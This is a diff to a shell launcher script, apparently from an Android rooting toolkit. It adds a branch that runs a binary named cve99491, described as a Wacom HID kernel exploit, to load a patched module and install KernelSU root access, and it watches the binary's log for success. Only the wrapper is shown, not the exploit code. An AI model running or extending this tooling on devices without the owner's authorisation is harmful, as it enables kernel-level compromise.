@@ -259,6 +259,64 @@ export CVE_KREL="$KREL"
 export CVE_KSUD="$D/ksud"
 export CVE_PARKED_FILE="$PARKED"
 
+# CVE-2026-99491 (Wacom HID write -> KernelSU).  Same manager/ksud extraction
+# and root_stage.sh as the 98260 path; the exploit binary patches the module,
+# loads it from the cap-check child and runs root_stage itself.
+if [ "${CVE_EXPLOIT:-98260}" = "99491" ]; then
+    chmod 755 "$D/cve99491" 2>/dev/null
+    if [ ! -x "$D/cve99491" ]; then
+        echo "FAIL=missing_asset (cve99491)"
+        exit 1
+    fi
+    echo "[99491] wacom HID exploit uid=$(id -u) selinux=$(getenforce) manager=$MGR"
+    export CVE_MANAGER_PKG="$MGR"
+    export CVE_ROOT_SCRIPT="$D/root_stage.sh"
+    LOG="$D/run99491.log"
+    : > "$LOG"
+    "$D/cve99491" > "$LOG" 2>&1 &
+    worker_pid=$!
+    ok=0
+    seen=0
+    while :; do
+        total=$(wc -l < "$LOG")
+        [ -n "$total" ] || total=0
+        if [ "$total" -gt "$seen" ]; then
+            tail -n +$((seen + 1)) "$LOG" | head -n $((total - seen))
+            seen=$total
+        fi
+        if grep -q '^ROOT DONE$' "$LOG"; then
+            ok=1
+            break
+        fi
+        if grep -q '^ROOT FAIL$' "$LOG"; then
+            ok=2
+            break
+        fi
+        if ! kill -0 "$worker_pid" 2>/dev/null; then
+            total=$(wc -l < "$LOG")
+            [ -n "$total" ] || total=0
+            if [ "$total" -gt "$seen" ]; then
+                tail -n +$((seen + 1)) "$LOG" | head -n $((total - seen))
+                seen=$total
+            fi
+            if wait "$worker_pid" 2>/dev/null; then
+                ok=1
+            else
+                ok=2
+            fi
+            break
+        fi
+        sleep 1
+    done
+    if [ "$ok" = 1 ]; then
+        echo "manager=$MGR"
+        echo DONE
+        exit 0
+    fi
+    echo "FAIL=cve99491"
+    exit 1
+fi
+
 # Run the launcher in the background with stdout/stderr in a regular file.
 # Do not use a pipeline: the shell would wait for the keeper even after the
 # reader stops at KSU_CHAIN_OK, and a worker that parks on a held zombie would
